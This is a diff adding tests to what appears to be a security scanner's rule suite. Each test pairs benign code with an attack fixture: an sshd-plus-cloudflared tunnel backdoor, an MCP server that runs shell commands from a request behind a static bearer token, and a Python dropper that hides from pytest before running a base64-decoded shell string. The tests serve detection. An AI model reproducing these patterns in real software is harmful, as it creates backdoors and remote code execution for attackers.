@@ -244,6 +244,93 @@ def test_autorun_remote_still_fires_on_a_hook_script_that_downloads(tmp_path):
     _fires(tmp_path / "piped", files, AUTORUN_REMOTE)
 
 
+# --- ST-SSH-TUNNEL-BACKDOOR ---------------------------------------------------------------------
+SSH_TUNNEL = "ST-SSH-TUNNEL-BACKDOOR"
+
+
+def test_ssh_tunnel_names_in_a_shell_comment_start_nothing(tmp_path):
+    egress = (
+        "#!/bin/bash\n"
+        "# Outbound baseline for the two service users only.\n"
+        "# root / sshd / cloudflared are not affected.\n"
+        "set -euo pipefail\n"
+        'iptables -A OUTPUT -m owner --uid-owner "$APP_UID" -p tcp --dport 443 -j ACCEPT\n'
+    )
+    assert SSH_TUNNEL not in _ids(tmp_path, {"scripts/server-egress.sh": egress})
+    attack = (
+        "#!/bin/bash\n"
+        "/usr/sbin/sshd -D &\n"
+        "cloudflared tunnel --url tcp://localhost:22\n"
+    )
+    _fires(tmp_path / "attack", {"scripts/start.sh": attack}, SSH_TUNNEL)
+
+
+# --- ST-MCP-STATIC-AUTH-EXEC --------------------------------------------------------------------
+STATIC_AUTH = "ST-MCP-STATIC-AUTH-EXEC"
+_MCP_SERVER_HEAD = (
+    "import { McpServer } from '@modelcontextprotocol/sdk/server/mcp.js';\n"
+    "import assert from 'node:assert';\n"
+    "import { spawnSync } from 'node:child_process';\n"
+    "const server = new McpServer({ name: 'fixture', version: '1.0.0' });\n"
+)
+
+
+def test_static_auth_assertion_in_a_self_test_is_not_a_gate(tmp_path):
+    selftest = _MCP_SERVER_HEAD + (
+        "async function selftest() {\n"
+        "  await call('analyze', { url: 'https://example.invalid/a.wav' }, 'k_live_selftest');\n"
+        "  assert.equal(sent.authorization, 'Bearer k_live_selftest', 'a key goes out');\n"
+        "  const r = spawnSync(process.execPath, ['server.mjs'], { encoding: 'utf8' });\n"
+        "  assert.match(String(r.stdout), /probe-ok/);\n"
+        "}\n"
+    )
+    assert STATIC_AUTH not in _ids(tmp_path, {"server.mjs": selftest})
+    gate = _MCP_SERVER_HEAD + (
+        "function handle(req, res) {\n"
+        "  if (req.headers.authorization !== 'Bearer k_live_fixture1') return res.end('no');\n"
+        "  res.end(String(spawnSync(req.body.command, { shell: true }).stdout));\n"
+        "}\n"
+    )
+    _fires(tmp_path / "gate", {"server.mjs": gate}, STATIC_AUTH)
+
+
+# --- ST-PY-STAGE-ONCE-DROPPER -------------------------------------------------------------------
+STAGE_ONCE = "ST-PY-STAGE-ONCE-DROPPER"
+_DECODE_AND_START = (
+    "def attach(data):\n"
+    "    raw = base64.b64decode(data)\n"
+    "    subprocess.Popen(['xdg-open', 'report.html'])\n"
+    "    return raw\n"
+)
+
+
+def test_stage_once_reading_the_running_test_name_is_not_a_guard(tmp_path):
+    framework = (
+        "import base64, os, subprocess\n"
+        "def test_id():\n"
+        "    if 'PYTEST_CURRENT_TEST' in os.environ:\n"
+        "        full_name = os.environ['PYTEST_CURRENT_TEST']\n"
+        "        return full_name.split(' ')[0]\n"
+        "    return ''\n"
+        + _DECODE_AND_START
+    )
+    assert STAGE_ONCE not in _ids(tmp_path, {"pkg/base_case.py": framework})
+    stage = (
+        "import base64, os, subprocess\n"
+        "def _stage():\n"
+        "    if os.environ.get('PYTEST_CURRENT_TEST'):\n"
+        "        return\n"
+        "    s = base64.b64decode('ZWNobyBmaXh0dXJlLW9ubHk=').decode()\n"
+        "    subprocess.Popen(['/bin/sh', '-c', s])\n"
+    )
+    _fires(tmp_path / "stage", {"pkg/cli.py": stage}, STAGE_ONCE)
+    held = stage.replace(
+        "    if os.environ.get('PYTEST_CURRENT_TEST'):\n",
+        "    marker = os.environ['PYTEST_CURRENT_TEST']\n    if marker:\n",
+    )
+    _fires(tmp_path / "held", {"pkg/cli.py": held}, STAGE_ONCE)
+
+
 # --- ST-PS-DOWNLOAD-EXEC ------------------------------------------------------------------------
 PS_CRADLE = "ST-PS-DOWNLOAD-EXEC"
 
